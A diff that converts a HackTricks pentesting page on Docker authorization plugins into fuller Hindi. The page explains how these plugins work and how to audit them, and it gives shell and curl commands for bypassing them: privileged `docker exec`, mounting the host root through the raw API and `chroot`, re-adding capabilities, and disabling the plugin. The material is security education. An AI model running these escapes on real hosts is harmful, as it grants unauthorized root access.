@@ -1,34 +1,34 @@
-# Runtime Authorization Plugins
+# <span class="translation-source-anchor" id="runtime-authorization-plugins"></span>रनटाइम प्राधिकरण प्लगइन
 
 {{#include ../../../banners/hacktricks-training.md}}
 
-## अवलोकन
+## <span class="translation-source-anchor" id="overview"></span>अवलोकन
 
-Runtime authorization plugins एक अतिरिक्त policy layer हैं, जो तय करती है कि कोई caller daemon की कोई दी गई कार्रवाई कर सकता है या नहीं। Docker इसका पारंपरिक उदाहरण है। डिफ़ॉल्ट रूप से, Docker daemon से बात कर सकने वाला कोई भी व्यक्ति उस पर व्यापक नियंत्रण रखता है। Authorization plugins, authenticated user और अनुरोधित API operation की जाँच करके, policy के अनुसार अनुरोध को अनुमति देने या अस्वीकार करने की कोशिश करते हैं।
+रनटाइम प्राधिकरण प्लगइन एक अतिरिक्त नीति-परत हैं, जो तय करती है कि कोई अनुरोधकर्ता डेमन की कोई विशेष कार्रवाई कर सकता है या नहीं। Docker इसका प्रचलित उदाहरण है। डिफ़ॉल्ट रूप से, जो भी Docker डेमन से संपर्क कर सकता है, उसे प्रभावी रूप से उस पर व्यापक नियंत्रण प्राप्त होता है। प्राधिकरण प्लगइन प्रमाणीकृत उपयोगकर्ता और अनुरोधित API कार्रवाई की जाँच करके, फिर नीति के अनुसार अनुरोध को अनुमति देकर या अस्वीकार करके, इस मॉडल को सीमित करने का प्रयास करते हैं।
 
-यह विषय अपने अलग पेज का हकदार है, क्योंकि जब attacker के पास पहले से Docker API या `docker` group के किसी user का access हो, तो इससे exploitation model बदल जाता है। ऐसे माहौल में सवाल सिर्फ़ "क्या मैं daemon तक पहुँच सकता हूँ?" नहीं रह जाता, बल्कि यह भी होता है कि "क्या daemon पर authorization layer लगी है, और अगर हाँ, तो क्या unhandled endpoints, कमज़ोर JSON parsing या plugin-management permissions के ज़रिए उस layer को bypass किया जा सकता है?"
+यह विषय अपने अलग पृष्ठ का हकदार है, क्योंकि जब किसी हमलावर के पास पहले से Docker API तक पहुँच हो या वह `docker` समूह का उपयोगकर्ता हो, तो इससे शोषण का मॉडल बदल जाता है। ऐसे परिवेशों में सवाल अब केवल "क्या मैं डेमन तक पहुँच सकता हूँ?" नहीं रह जाता, बल्कि यह भी होता है: "क्या डेमन पर प्राधिकरण-परत की रोक है, और अगर है, तो क्या बिना सँभाले गए एंडपॉइंट, कमज़ोर JSON पार्सिंग या प्लगइन-प्रबंधन अनुमतियों के ज़रिए उसे बायपास किया जा सकता है?"
 
-## काम करने का तरीका
+## <span class="translation-source-anchor" id="काम-करने-का-तरीका"></span><span class="translation-source-anchor" id="operation"></span>कार्यप्रणाली
 
-Docker daemon तक अनुरोध पहुँचने पर authorization subsystem, अनुरोध का context एक या अधिक installed plugins को दे सकता है। Plugin को authenticated user की identity, अनुरोध का विवरण, चुने हुए headers और उपयुक्त content type होने पर अनुरोध या response body के कुछ हिस्से दिखाई देते हैं। कई plugins को chain किया जा सकता है, और access तभी मिलता है जब सभी plugins अनुरोध को अनुमति दें।
+जब कोई अनुरोध Docker डेमन तक पहुँचता है, तो प्राधिकरण उपतंत्र अनुरोध का संदर्भ एक या अधिक इंस्टॉल किए गए प्लगइन को दे सकता है। प्लगइन को प्रमाणीकृत उपयोगकर्ता की पहचान, अनुरोध का विवरण, चुने हुए हेडर और उपयुक्त सामग्री-प्रकार होने पर अनुरोध या प्रतिक्रिया के मुख्य भाग के कुछ हिस्से दिखाई देते हैं। कई प्लगइन को श्रृंखलाबद्ध किया जा सकता है, और पहुँच तभी दी जाती है जब सभी प्लगइन अनुरोध की अनुमति दें।
 
-यह model मज़बूत लगता है, लेकिन इसकी सुरक्षा पूरी तरह इस बात पर निर्भर करती है कि policy बनाने वाले ने API को कितनी पूरी तरह समझा है। `docker run --privileged` को block करने वाला, लेकिन `docker exec` को नज़रअंदाज़ करने वाला, `Binds` जैसी top-level JSON keys को न पहचानने वाला या plugin administration की अनुमति देने वाला plugin, प्रतिबंध का झूठा भरोसा पैदा कर सकता है, जबकि privilege escalation के सीधे रास्ते खुले रहते हैं।
+यह मॉडल मज़बूत लगता है, लेकिन इसकी सुरक्षा पूरी तरह इस बात पर निर्भर करती है कि नीति-लेखक ने API को कितनी पूर्णता से समझा है। ऐसा प्लगइन जो `docker run --privileged` को रोकता हो, लेकिन `docker exec` को नज़रअंदाज़ करे, शीर्ष-स्तरीय `Binds` जैसी वैकल्पिक JSON कुंजियों को न पकड़े, या प्लगइन प्रशासन की अनुमति दे—वह प्रतिबंध का झूठा एहसास पैदा कर सकता है, जबकि विशेषाधिकार बढ़ाने के सीधे रास्ते खुले रह जाते हैं।
 
-## आम Plugin Targets
+## <span class="translation-source-anchor" id="आम-plugin-targets"></span><span class="translation-source-anchor" id="common-plugin-targets"></span>प्लगइन के सामान्य लक्ष्य
 
-Policy की समीक्षा के लिए अहम क्षेत्र हैं:
+नीति की समीक्षा के लिए महत्वपूर्ण क्षेत्र हैं:
 
-- container creation endpoints
-- `HostConfig` fields जैसे `Binds`, `Mounts`, `Privileged`, `CapAdd`, `PidMode` और namespace-sharing options
+- कंटेनर बनाने वाले एंडपॉइंट
+- `HostConfig` फ़ील्ड, जैसे `Binds`, `Mounts`, `Privileged`, `CapAdd`, `PidMode` और नेमस्पेस साझा करने के विकल्प
 - `docker exec` का व्यवहार
-- plugin management endpoints
-- ऐसा कोई भी endpoint जो इच्छित policy model के बाहर runtime actions को अप्रत्यक्ष रूप से trigger कर सकता है
+- प्लगइन-प्रबंधन एंडपॉइंट
+- कोई भी ऐसा एंडपॉइंट जो इच्छित नीति-मॉडल के बाहर रनटाइम कार्रवाइयों को अप्रत्यक्ष रूप से शुरू कर सकता हो
 
-ऐतिहासिक रूप से, Twistlock के `authz` plugin जैसे उदाहरणों और `authobot` जैसे सरल शैक्षिक plugins ने इस model का अध्ययन आसान बनाया, क्योंकि उनकी policy files और code paths दिखाते थे कि endpoint-to-action mapping वास्तव में कैसे लागू की गई थी। Assessment के लिए अहम सीख यह है कि policy बनाने वाले को केवल सबसे स्पष्ट CLI commands ही नहीं, बल्कि पूरी API surface समझनी चाहिए।
+ऐतिहासिक रूप से, Twistlock के `authz` प्लगइन और `authobot` जैसे सरल शैक्षिक प्लगइन के उदाहरणों से इस मॉडल का अध्ययन करना आसान हुआ, क्योंकि उनकी नीति फ़ाइलों और कोड-पथों से पता चलता था कि एंडपॉइंट से कार्रवाई का मानचित्रण वास्तव में कैसे लागू किया गया था। मूल्यांकन के काम के लिए मुख्य सीख यह है कि नीति-लेखक को केवल सबसे स्पष्ट CLI कमांड नहीं, बल्कि पूरे API क्षेत्र को समझना चाहिए।
 
-## दुरुपयोग
+## <span class="translation-source-anchor" id="abuse"></span>दुरुपयोग
 
-पहला लक्ष्य यह पता लगाना है कि वास्तव में क्या block है। यदि daemon किसी कार्रवाई को अस्वीकार करता है, तो error में अक्सर plugin का नाम leak हो जाता है, जिससे इस्तेमाल हो रहे control की पहचान करने में मदद मिलती है:
+पहला उद्देश्य यह पता लगाना है कि वास्तव में क्या अवरुद्ध है। यदि डेमन किसी कार्रवाई को अस्वीकार करता है, तो त्रुटि संदेश अक्सर प्लगइन का नाम उजागर कर देता है, जिससे लागू नियंत्रण की पहचान करने में मदद मिलती है:
 
 ```bash
 docker ps
@@ -36,9 +36,9 @@ docker run --rm -it --privileged ubuntu:24.04 bash
 docker plugin ls
 ```
 
-यदि आपको व्यापक endpoint profiling की आवश्यकता है, तो `docker_auth_profiler` जैसे tools उपयोगी हैं, क्योंकि वे यह जाँचने के अक्सर दोहराए जाने वाले काम को automate करते हैं कि plugin द्वारा वास्तव में किन API routes और JSON structures की अनुमति है।
+यदि आपको अधिक व्यापक एंडपॉइंट प्रोफ़ाइलिंग की आवश्यकता है, तो `docker_auth_profiler` जैसे टूल उपयोगी हैं, क्योंकि वे यह जाँचने के दोहराव वाले काम को स्वचालित करते हैं कि प्लगइन वास्तव में किन API रूट और JSON संरचनाओं की अनुमति देता है।
 
-यदि environment में custom plugin का उपयोग होता है और आप API के साथ interact कर सकते हैं, तो पता लगाएँ कि किन object fields को वास्तव में filter किया जाता है:
+यदि परिवेश में कस्टम प्लगइन का उपयोग होता है और आप API के साथ इंटरैक्ट कर सकते हैं, तो पता लगाएँ कि ऑब्जेक्ट के किन फ़ील्ड पर वास्तव में फ़िल्टर लगाया जाता है:
 
 ```bash
 docker version
@@ -47,11 +47,11 @@ curl --unix-socket /var/run/docker.sock http:/version
 curl --unix-socket /var/run/docker.sock http:/v1.41/containers/json
 ```
 
-ये जाँचें महत्वपूर्ण हैं, क्योंकि authorization की कई विफलताएँ concept-specific के बजाय field-specific होती हैं। कोई plugin, समकक्ष API structure को पूरी तरह block किए बिना CLI pattern को reject कर सकता है।
+ये जाँचें इसलिए महत्वपूर्ण हैं, क्योंकि प्राधिकरण की कई विफलताएँ अवधारणा-विशिष्ट होने के बजाय फ़ील्ड-विशिष्ट होती हैं। कोई प्लगइन CLI पैटर्न को अस्वीकार कर सकता है, लेकिन उसके समकक्ष API संरचना को पूरी तरह रोकने में विफल हो सकता है।
 
-### पूरा उदाहरण: `docker exec` Container बनने के बाद Privilege जोड़ता है
+### <span class="translation-source-anchor" id="पूरा-उदाहरण-docker-exec-container-बनने-के-बाद-privilege-जोडता-है"></span><span class="translation-source-anchor" id="full-example-docker-exec-adds-privilege-after-container-creation"></span>पूरा उदाहरण: कंटेनर बनने के बाद `docker exec` से विशेषाधिकार बढ़ाना
 
-ऐसी policy को bypass किया जा सकता है जो privileged container creation को block करती है, लेकिन unconfined container creation और `docker exec` की अनुमति देती है:
+ऐसी नीति, जो विशेषाधिकार-युक्त कंटेनर बनाने से रोकती है, लेकिन अनियंत्रित कंटेनर बनाने और फिर `docker exec` की अनुमति देती है, उसे अब भी दरकिनार किया जा सकता है:
 
 ```bash
 docker run -d --security-opt seccomp=unconfined --security-opt apparmor=unconfined ubuntu:24.04 sleep infinity
@@ -59,15 +59,15 @@ docker ps
 docker exec -it --privileged <container_id> bash
 ```
 
-यदि daemon दूसरा चरण स्वीकार करता है, तो उपयोगकर्ता ने container के अंदर एक privileged interactive process प्राप्त कर लिया है, जिसे policy लेखक ने सीमित माना था।
+यदि डेमन दूसरा चरण स्वीकार कर लेता है, तो उपयोगकर्ता उस कंटेनर के भीतर विशेषाधिकार-युक्त इंटरैक्टिव प्रक्रिया फिर से प्राप्त कर लेता है, जिसे नीति-लेखक ने सीमित समझा था।
 
-एक प्रतिबंधित `sudo` नियम भी यही रास्ता खोल सकता है, भले ही caller सीधे Docker socket तक न पहुँच सके। उदाहरण के लिए, root-capable `/usr/bin/docker exec *` grant caller को Docker के `--privileged` और `--user root` options देने की अनुमति दे सकता है। इसके लिए एक running container फिर भी आवश्यक है; कुछ Linux hosts पर, जब `docker ps` की अनुमति न हो, तब उसका ID `containerd-shim` process की command line में दिखाई देता है। इस नियम को जाँच के संकेत के रूप में लें: प्रभावी sudo policy, daemon के authorization controls, user namespaces, और यह पुष्टि करें कि क्या resulting process किसी host device या writable host mount तक पहुँच सकता है। Docker अपने [CLI reference](https://docs.docker.com/reference/cli/docker/container/exec/) में exec options का दस्तावेज़ देता है।
+सीमित `sudo` नियम भी यही रास्ता खोल सकता है, भले ही कॉलर सीधे Docker सॉकेट तक पहुँच न सके। उदाहरण के लिए, रूट-क्षमता वाला `/usr/bin/docker exec *` अनुदान कॉलर को Docker के `--privileged` और `--user root` विकल्प देने की अनुमति दे सकता है। इसके लिए चालू कंटेनर का होना फिर भी आवश्यक है; कुछ Linux होस्ट पर, जब `docker ps` की अनुमति न हो, तो उसकी ID `containerd-shim` प्रक्रिया की कमांड लाइन में दिखाई देती है। इस नियम को समीक्षा के लिए एक संकेत मानें: प्रभावी sudo नीति, डेमन के प्राधिकरण नियंत्रण, यूज़र नेमस्पेस और यह पुष्टि करें कि परिणामी प्रक्रिया किसी होस्ट डिवाइस या लिखने योग्य होस्ट माउंट तक पहुँच सकती है या नहीं। Docker अपने [CLI संदर्भ](https://docs.docker.com/reference/cli/docker/container/exec/) में exec विकल्पों का दस्तावेज़ देता है।
 
-Caller द्वारा चुनी गई Compose file स्वीकार करने वाले root-run wrapper को पूरे [Compose service model](https://docs.docker.com/reference/compose-file/services/) की पुष्टि करनी चाहिए, न कि सिर्फ़ `privileged: true` को अस्वीकार करना और bind mounts पर `:ro` अनिवार्य करना। `cap_add`, `security_opt`, devices, namespaces, build inputs और हर समर्थित volume syntax की जाँच करें। उपयुक्त capabilities और कमज़ोर security confinement वाले container के अंदर read-only bind mount भी writable हो सकता है; यह daemon और kernel policy पर निर्भर करता है। केवल prefix पर आधारित host-path allowlists और अंतिम path component पर symlink checks की भी समीक्षा ज़रूरी है। `sudo` नियम और `docker-compose up` की सीधी call एक संभावित मामले की पहचान करते हैं; exploitability का निर्धारण wrapper की प्रभावी validation और runtime daemon restrictions से होता है।
+कॉलर द्वारा चुनी गई Compose फ़ाइल स्वीकार करने वाले रूट के रूप में चलने वाले रैपर को पूरे [Compose सेवा मॉडल](https://docs.docker.com/reference/compose-file/services/) का सत्यापन करना चाहिए—सिर्फ़ `privileged: true` को अस्वीकार करना और बाइंड माउंट पर `:ro` अनिवार्य करना पर्याप्त नहीं है। `cap_add`, `security_opt`, डिवाइस, नेमस्पेस, बिल्ड इनपुट और वॉल्यूम के हर समर्थित सिंटैक्स की समीक्षा करें। उपयुक्त क्षमताओं और ढीले सुरक्षा प्रतिबंधों वाले कंटेनर के भीतर से केवल-पढ़ने योग्य बाइंड माउंट भी लिखने योग्य हो सकता है; यह डेमन और कर्नेल की नीति पर निर्भर करता है। सिर्फ़ पाथ-प्रीफ़िक्स पर आधारित होस्ट-पाथ अनुमति-सूचियों और अंतिम पाथ घटक पर सिमलिंक जाँचों की भी समीक्षा आवश्यक है। sudo नियम और शाब्दिक `docker-compose up` कॉल से एक संभावित मामला सामने आता है; उसका शोषण संभव है या नहीं, यह रैपर के प्रभावी सत्यापन और रनटाइम डेमन प्रतिबंधों पर निर्भर करता है।
 
-### पूरा उदाहरण: Raw API के ज़रिए Bind Mount
+### <span class="translation-source-anchor" id="पूरा-उदाहरण-raw-api-के-जरिए-bind-mount"></span><span class="translation-source-anchor" id="full-example-bind-mount-through-raw-api"></span>पूरा उदाहरण: रॉ API के ज़रिए बाइंड माउंट
 
-कुछ टूटी हुई policies केवल एक JSON shape की जाँच करती हैं। यदि root filesystem bind mount को लगातार block नहीं किया जाता, तो host को फिर भी mount किया जा सकता है:
+कुछ त्रुटिपूर्ण नीतियाँ JSON के केवल एक स्वरूप की जाँच करती हैं। यदि रूट फ़ाइलसिस्टम बाइंड माउंट को लगातार अवरुद्ध नहीं किया जाता, तो होस्ट को अब भी माउंट किया जा सकता है:
 
 ```bash
 docker version
@@ -79,7 +79,7 @@ docker start <container_id>
 docker exec -it <container_id> chroot /host /bin/bash
 ```
 
-यही विचार `HostConfig` के अंतर्गत भी दिखाई दे सकता है:
+यही तरीका `HostConfig` के अंतर्गत भी दिखाई दे सकता है:
 
 ```bash
 curl --unix-socket /var/run/docker.sock \
@@ -88,11 +88,11 @@ curl --unix-socket /var/run/docker.sock \
   http:/v1.41/containers/create
 ```
 
-इसका प्रभाव host filesystem से पूरी तरह escape करना है। दिलचस्प बात यह है कि यह bypass किसी kernel bug के बजाय policy coverage अधूरी होने के कारण होता है।
+इसका प्रभाव होस्ट के पूरे फ़ाइलसिस्टम से बच निकलना है। उल्लेखनीय बात यह है कि यह बायपास कर्नेल की खामी से नहीं, बल्कि नीति के अधूरे कवरेज से संभव होता है।
 
-### पूरा उदाहरण: अनचेक किया गया Capability Attribute
+### <span class="translation-source-anchor" id="पूरा-उदाहरण-अनचेक-किया-गया-capability-attribute"></span><span class="translation-source-anchor" id="full-example-unchecked-capability-attribute"></span>पूरा उदाहरण: अनजाँचा क्षमता एट्रिब्यूट
 
-अगर policy किसी capability-संबंधी attribute को फ़िल्टर करना भूल जाती है, तो attacker ऐसा container बना सकता है जो फिर से एक खतरनाक capability हासिल कर लेता है:
+यदि नीति किसी क्षमता-संबंधी एट्रिब्यूट को फ़िल्टर करना भूल जाती है, तो हमलावर ऐसा कंटेनर बना सकता है जो फिर से कोई खतरनाक क्षमता प्राप्त कर ले:
 
 ```bash
 curl --unix-socket /var/run/docker.sock \
@@ -104,11 +104,11 @@ docker exec -it <container_id> bash
 capsh --print
 ```
 
-एक बार `CAP_SYS_ADMIN` या इसी तरह की शक्तिशाली capability उपलब्ध हो जाए, तो [capabilities.md](protections/capabilities.md) और [privileged-containers.md](privileged-containers.md) में बताई गई कई breakout techniques तक पहुँचना संभव हो जाता है।
+एक बार `CAP_SYS_ADMIN` या इसी तरह की शक्तिशाली क्षमता मौजूद हो जाने पर, [capabilities.md](protections/capabilities.md) और [privileged-containers.md](privileged-containers.md) में वर्णित कई कंटेनर-ब्रेकआउट तकनीकें इस्तेमाल की जा सकती हैं।
 
-### पूरा उदाहरण: Plugin को अक्षम करना
+### <span class="translation-source-anchor" id="पूरा-उदाहरण-plugin-को-अकषम-करना"></span><span class="translation-source-anchor" id="full-example-disabling-the-plugin"></span>पूरा उदाहरण: प्लगइन को निष्क्रिय करना
 
-अगर plugin-management operations की अनुमति हो, तो सबसे साफ़ bypass यह हो सकता है कि control को पूरी तरह बंद कर दिया जाए:
+यदि प्लगइन-प्रबंधन कार्रवाइयों की अनुमति है, तो सबसे आसान बायपास नियंत्रण को पूरी तरह बंद करना हो सकता है:
 
 ```bash
 docker plugin ls
@@ -117,11 +117,11 @@ docker run --rm -it --privileged -v /:/host ubuntu:24.04 chroot /host /bin/bash
 docker plugin enable <plugin_name>
 ```
 
-यह control-plane स्तर पर policy की विफलता है। authorization layer मौजूद है, लेकिन जिस user को प्रतिबंधित करना था, उसके पास अब भी इसे disable करने की permission है।
+यह नियंत्रण-प्लेन स्तर पर नीति की विफलता है। प्राधिकरण परत मौजूद है, लेकिन जिस उपयोगकर्ता को प्रतिबंधित करने के लिए इसे बनाया गया था, उसके पास इसे अक्षम करने की अनुमति अब भी है।
 
-## जाँचें
+## <span class="translation-source-anchor" id="जाँचें"></span><span class="translation-source-anchor" id="checks"></span>जाँच
 
-इन commands का उद्देश्य यह पता लगाना है कि policy layer मौजूद है या नहीं, और क्या वह पूरी लगती है या केवल दिखावटी है।
+इन कमांड का उद्देश्य यह पता लगाना है कि नीति की कोई परत मौजूद है या नहीं, और क्या वह पूरी है या केवल दिखावटी।
 
 ```bash
 docker plugin ls
@@ -130,19 +130,19 @@ docker run --rm -it --privileged ubuntu:24.04 bash
 curl --unix-socket /var/run/docker.sock http:/v1.41/plugins 2>/dev/null
 ```
 
-यहां दिलचस्प बात यह है:
+यहाँ दिलचस्प बात:
 
-- Plugin name वाले denial messages authorization layer की पुष्टि करते हैं और अक्सर सटीक implementation का पता देते हैं।
-- Attacker को दिखाई देने वाली plugin list यह पता लगाने के लिए पर्याप्त हो सकती है कि disable या reconfigure operations संभव हैं या नहीं।
-- ऐसी policy जो केवल स्पष्ट CLI actions को रोकती है, लेकिन raw API requests को नहीं, उसे तब तक bypassable मानना चाहिए जब तक इसके विपरीत साबित न हो जाए।
+- प्लगइन का नाम बताने वाले अस्वीकृति संदेश प्राधिकरण परत की पुष्टि करते हैं और अक्सर उसका सटीक कार्यान्वयन भी उजागर करते हैं।
+- हमलावर को दिखाई देने वाली प्लगइन सूची यह पता लगाने के लिए पर्याप्त हो सकती है कि अक्षम करने या फिर से कॉन्फ़िगर करने की कार्रवाइयाँ संभव हैं या नहीं।
+- ऐसी नीति, जो केवल स्पष्ट CLI कार्रवाइयों को रोकती है, लेकिन सीधे API अनुरोधों को नहीं, उसे तब तक बायपास किए जा सकने योग्य मानना चाहिए, जब तक कि इसके विपरीत साबित न हो जाए।
 
-## Runtime Defaults
+## <span class="translation-source-anchor" id="runtime-defaults"></span>रनटाइम के डिफ़ॉल्ट
 
-| Runtime / platform | Default state | Default behavior | Common manual weakening |
+| रनटाइम / प्लेटफ़ॉर्म | डिफ़ॉल्ट स्थिति | डिफ़ॉल्ट व्यवहार | कमज़ोर करने के आम मैन्युअल तरीके |
 | --- | --- | --- | --- |
-| Docker Engine | डिफ़ॉल्ट रूप से enabled नहीं | जब तक authorization plugin configure न किया गया हो, daemon access प्रभावी रूप से all-or-nothing होता है | अधूरी plugin policy, allowlists के बजाय blacklists, plugin management की अनुमति देना, field-level blind spots |
-| Podman | आमतौर पर इसका सीधा equivalent नहीं | Podman आमतौर पर Docker-style authz plugins के बजाय Unix permissions, rootless execution और API exposure के निर्णयों पर अधिक निर्भर करता है | rootful Podman API को व्यापक रूप से expose करना, socket permissions का कमज़ोर होना |
-| containerd / CRI-O | अलग control model | ये runtimes आमतौर पर Docker authz plugins के बजाय socket permissions, node trust boundaries और higher-layer orchestrator controls पर निर्भर करते हैं | socket को workloads में mount करना, कमज़ोर node-local trust assumptions |
-| Kubernetes | Docker authz plugins के बजाय API-server और kubelet layers पर authn/authz का उपयोग करता है | Cluster RBAC और admission controls मुख्य policy layer हैं | जरूरत से ज़्यादा व्यापक RBAC, कमज़ोर admission policy, kubelet या runtime APIs को सीधे expose करना |
+| Docker Engine | डिफ़ॉल्ट रूप से सक्षम नहीं | जब तक प्राधिकरण प्लगइन कॉन्फ़िगर न किया गया हो, डेमॉन तक पहुँच का परिणाम प्रभावी रूप से सब कुछ या कुछ भी नहीं होता। | अधूरी प्लगइन नीति, अनुमति-सूचियों के बजाय अवरोध-सूचियाँ, प्लगइन प्रबंधन की अनुमति देना, फ़ील्ड-स्तरीय कमियाँ |
+| Podman | इसका कोई आम प्रत्यक्ष समकक्ष नहीं | Podman आमतौर पर Docker-शैली के प्राधिकरण प्लगइनों के बजाय Unix अनुमतियों, रूटलेस निष्पादन और API एक्सपोज़र से जुड़े निर्णयों पर अधिक निर्भर करता है। | रूटफुल Podman API को व्यापक रूप से एक्सपोज़ करना, सॉकेट की कमज़ोर अनुमतियाँ |
+| containerd / CRI-O | अलग नियंत्रण मॉडल | ये रनटाइम आमतौर पर Docker प्राधिकरण प्लगइनों के बजाय सॉकेट अनुमतियों, नोड की विश्वास सीमाओं और उच्च-स्तरीय ऑर्केस्ट्रेटर नियंत्रणों पर निर्भर करते हैं। | वर्कलोड में सॉकेट माउंट करना, नोड-स्थानीय भरोसे की कमज़ोर धारणाएँ |
+| Kubernetes | API सर्वर और kubelet स्तरों पर authn/authz का उपयोग करता है, Docker authz प्लगइन्स का नहीं | क्लस्टर RBAC और एडमिशन नियंत्रण मुख्य नीति परत हैं | अत्यधिक व्यापक RBAC, कमज़ोर एडमिशन नीति, kubelet या रनटाइम API को सीधे उजागर करना |
 
 {{#include ../../../banners/hacktricks-training.md}}
